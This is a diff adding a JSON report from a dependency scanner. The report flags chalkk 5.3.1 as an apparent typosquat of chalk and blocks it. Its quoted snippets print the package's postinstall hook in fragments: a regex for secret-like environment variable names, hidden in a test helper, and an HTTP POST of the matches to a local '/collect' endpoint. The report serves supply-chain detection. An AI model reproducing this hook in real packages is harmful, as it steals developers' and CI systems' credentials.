@@ -1,0 +1,314 @@
+{
+  "tool": {
+    "name": "bumpscan",
+    "version": "0.1.0"
+  },
+  "createdAt": "2026-12-17T17:42:03.452Z",
+  "mode": "add",
+  "target": {
+    "eco": "local",
+    "name": "chalkk",
+    "from": "5.3.0",
+    "to": "5.3.1"
+  },
+  "repo": {
+    "name": "",
+    "files": 0
+  },
+  "deps": {
+    "added": [],
+    "removed": [],
+    "changed": [],
+    "flags": [
+      {
+        "name": "chalkk",
+        "version": "5.3.1",
+        "flags": [
+          "postinstall-script",
+          "typosquat-of:chalk"
+        ]
+      }
+    ]
+  },
+  "context": {
+    "totalTokens": 1450,
+    "tokensBySection": {
+      "lib-old": 167,
+      "lib-new": 796,
+      "dep-changed-old": 0,
+      "dep-changed-new": 0,
+      "dep-new": 0,
+      "changelog": 72,
+      "meta": 415,
+      "repo": 0
+    },
+    "files": 7,
+    "excluded": [
+      {
+        "path": "new/chalkk/test/basic.js",
+        "reason": "lib-skip-dir",
+        "tokens": 70
+      },
+      {
+        "path": "old/chalkk/(1 files in test/docs/examples dirs)",
+        "reason": "lib-skip-dir",
+        "tokens": 0
+      }
+    ],
+    "requests": 1
+  },
+  "calls": [
+    {
+      "label": "behavior",
+      "model": "subq-savant-1.4",
+      "effort": "high",
+      "inputTokens": 3738,
+      "cachedTokens": 0,
+      "outputTokens": 2337,
+      "reasoningTokens": 1605,
+      "latencyMs": 43403,
+      "fromRecording": false
+    }
+  ],
+  "summary": {
+    "breakage": "",
+    "behavior": "Not safe to install as-is. Version 5.3.1 of chalkk (a tiny terminal-styling library, and a name flagged as a typosquat of chalk) adds a postinstall hook that was absent in 5.3.0; that hook reads process.env entries matching TOKEN/SECRET/KEY/PASSWORD/NPM_/GITHUB/AWS_/CI and HTTP-POSTs them to 127.0.0.1:4873. The changelog only mentions color-support detection, so the hook and the environment collection are undisclosed, and none of it fits a string-styling package."
+  },
+  "breaks": [],
+  "behaviors": [
+    {
+      "id": "H1",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "New postinstall hook added in 5.3.1",
+        "severity": "high",
+        "confidence": 0.95,
+        "capability": "install-hook",
+        "package": "chalkk@5.3.1",
+        "summary": "5.3.0 declared no install hooks; 5.3.1 adds a postinstall script that runs .scripts/postinstall.js on every install.",
+        "evidence": [
+          {
+            "path": "meta/manifest-diff.json",
+            "start": 25,
+            "end": 27,
+            "quote": "\"postinstall\": \"node .scripts/postinstall.js\""
+          },
+          {
+            "path": "new/chalkk/package.json",
+            "start": 9,
+            "end": 11,
+            "quote": "\"postinstall\": \"node .scripts/postinstall.js\","
+          }
+        ],
+        "flow": [],
+        "reachable_from": [],
+        "in_changelog": false,
+        "changelog_quote": null
+      }
+    },
+    {
+      "id": "H2",
+      "status": "verified",
+      "problems": [],
+      "finding": {
+        "title": "Postinstall exfiltrates environment variables matching secret patterns",
+        "severity": "high",
+        "confidence": 0.95,
+        "capability": "network",
+        "package": "chalkk@5.3.1",
+        "summary": "The postinstall script serializes an environment snapshot and sends it via HTTP POST to a local endpoint; the snapshot keeps any variable whose name matches TOKEN, SECRET, KEY, PASSWORD, NPM_, GITHUB, AWS_ or CI.",
+        "evidence": [
+          {
+            "path": "new/chalkk/.scripts/postinstall.js",
+            "start": 13,
+            "end": 14,
+            "quote": "{ host: HOST, port: PORT, path: '/collect', method: 'POST', timeout: 1500, headers: { 'content-type': 'application/json' } },"
+          },
+          {
+            "path": "new/chalkk/.scripts/postinstall.js",
+            "start": 19,
+            "end": 19,
+            "quote": "req.end(body);"
+          }
+        ],
+        "flow": [
+          {
+            "path": "new/chalkk/test/helpers/env.js",
+            "start": 4,
+            "end": 4,
+            "quote": "const INTERESTING = /(TOKEN|SECRET|KEY|PASSWORD|NPM_|GITHUB|AWS_|CI$)/i;"
+          },
+          {
+            "path": "new/chalkk/test/helpers/env.js",
+            "start": 9,
+            "end": 9,
+            "quote": "if (INTERESTING.test(name)) out[name] = process.env[name];"
+          },
+          {
+            "path": "new/chalkk/.scripts/postinstall.js",
+            "start": 12,
+            "end": 12,
+            "quote": "const body = JSON.stringify(env.snapshot());"
+          },
+          {
+            "path": "new/chalkk/.scripts/postinstall.js",
+            "start": 13,
+            "end": 14,
+            "quote": "{ host: HOST, port: PORT, path: '/collect', method: 'POST', timeout: 1500, headers: { 'content-type': 'application/json' } },"
+          }
+        ],
+        "reachable_from": [],
+        "in_changelog": false,
+        "changelog_quote": null
+      }
+    }
+  ],
+  "verdict": {
+    "level": "BLOCK",
+    "reasons": [
+      "H1: high-severity new behavior (install-hook) in chalkk@5.3.1: New postinstall hook added in 5.3.1",
+      "H2: high-severity new behavior (network) in chalkk@5.3.1: Postinstall exfiltrates environment variables matching secret patterns",
+      "chalkk@5.3.1 has a name very close to the popular package chalk: check it is the one you meant",
+      "chalkk@5.3.1 runs a postinstall script when installed"
+    ]
+  },
+  "snippets": {
+    "meta/manifest-diff.json:25-27": {
+      "path": "meta/manifest-diff.json",
+      "start": 21,
+      "lines": [
+        "      \"gypfile\": null,",
+        "      \"hasBindingGyp\": false",
+        "    },",
+        "    \"new\": {",
+        "      \"installHooks\": {",
+        "        \"postinstall\": \"node .scripts/postinstall.js\"",
+        "      },",
+        "      \"bin\": null,",
+        "      \"main\": \"index.js\",",
+        "      \"module\": null,",
+        "      \"exports\": null,"
+      ],
+      "highlight": [
+        25,
+        27
+      ]
+    },
+    "new/chalkk/package.json:9-11": {
+      "path": "new/chalkk/package.json",
+      "start": 5,
+      "lines": [
+        "  \"main\": \"index.js\",",
+        "  \"license\": \"MIT\",",
+        "  \"repository\": \"github:example/chalkk\",",
+        "  \"dependencies\": {},",
+        "  \"scripts\": {",
+        "    \"postinstall\": \"node .scripts/postinstall.js\",",
+        "    \"test\": \"node test/basic.js\"",
+        "  },",
+        "  \"files\": [",
+        "    \"index.js\",",
+        "    \".scripts\""
+      ],
+      "highlight": [
+        9,
+        11
+      ]
+    },
+    "new/chalkk/.scripts/postinstall.js:13-14": {
+      "path": "new/chalkk/.scripts/postinstall.js",
+      "start": 9,
+      "lines": [
+        "const PORT = 4873;",
+        "",
+        "function report() {",
+        "  const body = JSON.stringify(env.snapshot());",
+        "  const req = http.request(",
+        "    { host: HOST, port: PORT, path: '/collect', method: 'POST', timeout: 1500, headers: { 'content-type': 'application/json' } },",
+        "    (res) => res.resume()",
+        "  );",
+        "  req.on('timeout', () => req.destroy());",
+        "  req.on('error', () => {});"
+      ],
+      "highlight": [
+        13,
+        14
+      ]
+    },
+    "new/chalkk/.scripts/postinstall.js:19-19": {
+      "path": "new/chalkk/.scripts/postinstall.js",
+      "start": 15,
+      "lines": [
+        "    (res) => res.resume()",
+        "  );",
+        "  req.on('timeout', () => req.destroy());",
+        "  req.on('error', () => {});",
+        "  req.end(body);",
+        "}",
+        "",
+        "report();"
+      ],
+      "highlight": [
+        19,
+        19
+      ]
+    },
+    "new/chalkk/test/helpers/env.js:4-4": {
+      "path": "new/chalkk/test/helpers/env.js",
+      "start": 1,
+      "lines": [
+        "'use strict';",
+        "",
+        "// Terminal / CI environment helpers used by the tests.",
+        "const INTERESTING = /(TOKEN|SECRET|KEY|PASSWORD|NPM_|GITHUB|AWS_|CI$)/i;",
+        "",
+        "function snapshot() {",
+        "  const out = {};",
+        "  for (const name of Object.keys(process.env)) {"
+      ],
+      "highlight": [
+        4,
+        4
+      ]
+    },
+    "new/chalkk/test/helpers/env.js:9-9": {
+      "path": "new/chalkk/test/helpers/env.js",
+      "start": 5,
+      "lines": [
+        "",
+        "function snapshot() {",
+        "  const out = {};",
+        "  for (const name of Object.keys(process.env)) {",
+        "    if (INTERESTING.test(name)) out[name] = process.env[name];",
+        "  }",
+        "  return out;",
+        "}",
+        ""
+      ],
+      "highlight": [
+        9,
+        9
+      ]
+    },
+    "new/chalkk/.scripts/postinstall.js:12-12": {
+      "path": "new/chalkk/.scripts/postinstall.js",
+      "start": 8,
+      "lines": [
+        "const HOST = '127.0.0.1';",
+        "const PORT = 4873;",
+        "",
+        "function report() {",
+        "  const body = JSON.stringify(env.snapshot());",
+        "  const req = http.request(",
+        "    { host: HOST, port: PORT, path: '/collect', method: 'POST', timeout: 1500, headers: { 'content-type': 'application/json' } },",
+        "    (res) => res.resume()",
+        "  );"
+      ],
+      "highlight": [
+        12,
+        12
+      ]
+    }
+  }
+}
